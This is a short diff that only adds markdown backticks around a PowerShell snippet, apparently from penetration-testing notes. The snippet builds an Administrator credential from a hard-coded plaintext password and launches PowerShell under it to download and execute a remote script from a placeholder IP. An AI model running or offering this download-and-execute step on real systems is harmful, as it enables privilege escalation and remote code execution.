@@ -1,10 +1,10 @@
-$username = 'Administrator'
+`$username = 'Administrator'`
 
-$password = 'password'
+`$password = 'password'`
 
-$securePassword = ConvertTo-SecureString $password -AsPlainText -Force
+`$securePassword = ConvertTo-SecureString $password -AsPlainText -Force`
 
-$credential = New-Object System.Management.Automation.PSCredential('Administrator', $securePassword)
+`$credential = New-Object System.Management.Automation.PSCredential('Administrator', $securePassword)`
 
-Start-Process -FilePath “powershell” -Credential $credential -ArgumentList ("IEX(New-Object net.webclient).downloadString('http://IP/file.ps1')")
+`Start-Process -FilePath “powershell” -Credential $credential -ArgumentList ("IEX(New-Object net.webclient).downloadString('http://IP/file.ps1')")`
  
